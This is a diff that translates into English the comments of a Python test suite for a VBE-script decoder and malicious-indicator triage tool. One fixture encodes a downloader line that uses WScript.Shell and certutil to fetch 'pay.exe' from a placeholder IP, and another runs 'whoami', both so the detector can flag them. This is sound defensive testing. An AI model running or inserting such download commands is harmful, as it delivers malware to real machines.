@@ -1,9 +1,9 @@
-"""test_vbs_decode_triage — dekode VBE + triase indikator, nol eksekusi.
+"""test_vbs_decode_triage — VBE decoding + indicator triage, zero execution.
 
-Fixture = blok encode asli terdokumentasi (sample publik Didier Stevens:
-'#@~^DgAAAA==\\ko$K6,JC\\x7fV^GJqAQAAA==^#~@' -> 'MsgBox "Hello"') + blok
-sintetis yang dihasilkan dari tabel format (deterministik) berisi
-indikator eksekusi/unduhan.
+Fixture = a real documented encoded block (Didier Stevens' public sample:
+'#@~^DgAAAA==\\ko$K6,JC\\x7fV^GJqAQAAA==^#~@' -> 'MsgBox "Hello"') + synthetic
+blocks generated from the format tables (deterministic) that contain
+execution/download indicators.
 """
 from __future__ import annotations
 
@@ -23,9 +23,9 @@ KNOWN_PLAIN = 'MsgBox "Hello"'
 
 
 def _encode(text: str) -> str:
-    """Encoder round-trip minimal utk fixture: cari char ter-encode yang
-    triple-nya menghasilkan byte plaintext pada kombinasi posisi tersebut
-    (inverse dari decode_block; char tanpa kandidat -> passthrough)."""
+    """Minimal round-trip encoder for fixtures: find the encoded char whose
+    triple yields the plaintext byte at that combination position
+    (inverse of decode_block; a char without a candidate -> passthrough)."""
     out = []
     for p, ch in enumerate(text):
         b = ord(ch)
@@ -60,7 +60,7 @@ def _tmp(tmp_path: Path, name: str, text: str) -> Path:
 # ---------- small units ----------
 
 def test_decode_known_sample():
-    # Payload 14-char hasil ekstraksi regex dari sample terdokumentasi
+    # 14-char payload extracted by regex from the documented sample
     m = vdt._RE_BLOCK.search(KNOWN)
     assert vdt.decode_block(m.group(1)) == KNOWN_PLAIN
 
@@ -84,11 +84,11 @@ def test_known_sample_no_findings(tmp_path):
     assert code == 0
     assert out["blocks_total"] == 1
     assert KNOWN_PLAIN in out["decoded_preview"][0]
-    assert out["finding_count"] == 0  # hello world = tak ada indikator
+    assert out["finding_count"] == 0  # hello world = no indicators
 
 
 def test_malicious_downloader_detected(tmp_path):
-    # satu baris (pisah statement ':') supaya tak perlu escape @&/@#
+    # one line (statements split by ':') so @&/@# needs no escaping
     payload = ('Set sh = CreateObject("WScript.Shell"): '
                'sh.Run "cmd.exe /c certutil -urlcache -f '
                'http://203.0.113.5/pay.exe c:\\\\pay.exe", 0: '
@@ -102,8 +102,8 @@ def test_malicious_downloader_detected(tmp_path):
 
 
 def test_false_positive_control_benign(tmp_path):
-    # skrip jinak: hanya MsgBox + komentar — tidak boleh ada indikator high
-    payload = "MsgBox \"Selamat datang\" ' komentar dokumentasi"
+    # benign script: only MsgBox + a comment — there must be no high indicator
+    payload = "MsgBox \"Welcome\" ' documentation comment"
     p = _tmp(tmp_path, "benign.vbe", _encode(payload))
     code, out = _run(p)
     assert code == 0
@@ -114,7 +114,7 @@ def test_redaction_on_by_default(tmp_path):
     payload = 'Set sh = CreateObject("WScript.Shell"): sh.Run "cmd.exe /c whoami"'
     p = _tmp(tmp_path, "r.vbe", _encode(payload))
     code, out = _run(p)
-    assert out["findings"], "harus ada indikator exec"
+    assert out["findings"], "an exec indicator is expected"
     for f in out["findings"]:
         if f.get("evidence", {}).get("sample"):
             assert len(f["evidence"]["sample"]) <= 82
@@ -123,7 +123,7 @@ def test_redaction_on_by_default(tmp_path):
 
 
 def test_fail_closed(tmp_path):
-    p = _tmp(tmp_path, "plain.vbs", "MsgBox \"bukan encode\"")
+    p = _tmp(tmp_path, "plain.vbs", "MsgBox \"not encoded\"")
     code, out = _run(p)
     assert code == 2 and out is None
     code2, _ = _run(tmp_path / "missing.vbe")
